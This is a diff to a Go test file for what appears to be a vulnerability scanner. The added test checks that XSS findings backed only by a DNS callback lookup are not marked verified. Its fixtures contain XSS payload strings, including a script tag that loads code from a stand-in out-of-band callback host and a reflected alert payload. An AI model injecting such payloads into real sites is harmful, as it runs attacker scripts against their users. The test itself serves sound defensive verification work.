@@ -5,6 +5,7 @@ import (
 	"sync"
 	"testing"
 
+	oobsrv "github.com/xalgord/xalgorix/v4/internal/oob"
 	"github.com/xalgord/xalgorix/v4/internal/scanctx"
 	"github.com/xalgord/xalgorix/v4/internal/tools"
 )
@@ -295,7 +296,7 @@ func TestCheckFalsePositive_XSSReflectionOnly(t *testing.T) {
 			"Reflected XSS in q parameter (browser-confirmed execution)",
 			"q parameter executes a script",
 			"high",
-			`Browser-confirmed XSS: a dialog:alert dialog carrying the nonce "XV-8f3a" fired while loading https://app.example.com/search?q=<script>alert('XV-8f3a')</script>. Recorded in the ledger.`,
+			`Browser-confirmed XSS: a dialog:alert dialog carrying the nonce "nonce-1" fired while loading https://app.example.com/search?q=<script>alert('XV-8f3a')</script>. Recorded in the ledger.`,
 			false,
 		},
 		{
@@ -3134,6 +3135,84 @@ func TestEngineSSRFProofLeavesTheCallbackRuleAlone(t *testing.T) {
 			t.Errorf("a callback claim without a token is accepted: %+v", got)
 		}
 	})
+}
+
+// A DNS lookup of the callback address leaves an XSS for manual review, however
+// the report words it. Other proof keeps its weight.
+func TestXSSNeedsMoreThanALookup(t *testing.T) {
+	const (
+		token   = "ctesttoken0000000000000000000abcd"
+		payload = "Sent comment=<script src=https://" + token + ".oast.example/a.js></script>\n"
+	)
+	dns := oobsrv.Interaction{Protocol: "dns", Method: "DNS"}
+	web := oobsrv.Interaction{Protocol: "https", Method: "GET", Path: "/a.js"}
+	confirms := func(evidence string) FindingVerifier {
+		return func(VerificationRequest) VerificationVerdict {
+			return VerificationVerdict{Confirmed: true, Evidence: evidence}
+		}
+	}
+	unsure := func(VerificationRequest) VerificationVerdict { return VerificationVerdict{Inconclusive: true} }
+	for name, c := range map[string]struct {
+		title, method, proof string
+		recorded             []oobsrv.Interaction
+		verifier             FindingVerifier
+		want                 bool
+	}{
+		"only looked up":                {"Blind XSS", "callback_received", payload + "The callback received 3 DNS interactions.", []oobsrv.Interaction{dns}, unsure, false},
+		"called exploited":              {"Stored XSS", "exploited", payload + "Callback received, the script ran.", []oobsrv.Interaction{dns}, unsure, false},
+		"other impact words":            {"Stored XSS", "exploited", payload + "GET /file?uuid=1 uid=7. DNS callback received.", []oobsrv.Interaction{dns}, unsure, false},
+		"old verify_oob text":           {"Blind XSS", "callback_received", payload + "DNS callback for the unique token received (3), proving payload execution (interactions: 0 non-scanner-HTTP, 3 DNS).", nil, unsure, false},
+		"no record, poll output":        {"Blind XSS", "callback_received", payload + "[1] DNS A from 198.51.100.7\n[2] DNS AAAA from 198.51.100.7", nil, unsure, false},
+		"no record, says no request":    {"Blind XSS", "callback_received", payload + "DNS lookup seen, no HTTP request arrived.", nil, unsure, false},
+		"verifier saw a lookup":         {"Blind XSS", "callback_received", payload + "The DNS callback arrived.", []oobsrv.Interaction{dns}, confirms("Sent it again, DNS callback received for " + token), false},
+		"fetched":                       {"Blind XSS", "callback_received", payload + "The callback received 1 DNS interaction.", []oobsrv.Interaction{dns, web}, unsure, true},
+		"no record, says it was":        {"Blind XSS", "callback_received", payload + "[1] DNS A from 198.51.100.7\n[2] GET /a.js from 198.51.100.7", nil, unsure, true},
+		"ran in a browser":              {"Reflected XSS", "exploited", payload + "Browser result: dialogs: ['nonce-1']. A DNS callback was also seen.", []oobsrv.Interaction{dns}, unsure, true},
+		"verifier ran it":               {"Stored XSS", "callback_received", payload + "The DNS callback arrived.", []oobsrv.Interaction{dns}, confirms("Opened the page: alert(document.domain) fired."), true},
+		"page that mentions DNS":        {"Reflected XSS", "exploited", payload + "x-dns-prefetch-control: off", nil, unsure, true},
+		"another class, only looked up": {"Blind XXE", "callback_received", "The parser loaded the entity: DNS callback received for " + token + ".oast.example", []oobsrv.Interaction{dns}, unsure, true},
+	} {
+		t.Run(name, func(t *testing.T) {
+			recordedCallbacks = func(text string) []oobsrv.Interaction {
+				if !strings.Contains(text, token) {
+					return nil
+				}
+				return c.recorded
+			}
+			t.Cleanup(func() { recordedCallbacks = oobsrv.RecordedFor })
+			id := "xss-lookup-" + strings.ReplaceAll(t.Name(), "/", "-")
+			sc := scanctx.New(id, "")
+			scanctx.Activate(sc)
+			t.Cleanup(func() { scanctx.Deactivate(id); CleanupContext(id) })
+			SetFindingVerifier(id, c.verifier)
+			t.Cleanup(func() { SetFindingVerifier(id, nil) })
+			r := tools.NewRegistry()
+			r.SetScanContextID(id)
+			Register(r)
+			cwe := "CWE-79"
+			if strings.Contains(c.title, "XXE") {
+				cwe = "CWE-611"
+			}
+			res, err := r.Execute("report_vulnerability", map[string]string{
+				"title": c.title + " in the contact form", "severity": "medium", "cwe_id": cwe, "target": "https://app.example", "endpoint": "/contact", "method": "POST",
+				"description": "Input from the contact form is used unsafely.", "impact": "An attacker acts as another user.", "verification_method": c.method,
+				"exploitation_proof": c.proof, "poc_description": "Send the form.", "remediation_steps": "Encode the output.",
+			})
+			if err != nil {
+				t.Fatal(err)
+			}
+			got := GetVulnerabilitiesForContext(id)
+			if len(got) != 1 {
+				t.Fatalf("want the finding saved, got %d: %s%s", len(got), res.Output, res.Error)
+			}
+			if got[0].Verified != c.want {
+				t.Errorf("verified=%v, want %v (tags %v): %s", got[0].Verified, c.want, got[0].Tags, res.Output)
+			}
+			if says := strings.Contains(res.Output, "not that the script ran"); says == c.want {
+				t.Errorf("explains the missing request: %v, verified: %v", says, c.want)
+			}
+		})
+	}
 }
 
 func TestBlindXSSProofNeedsAFetch(t *testing.T) {
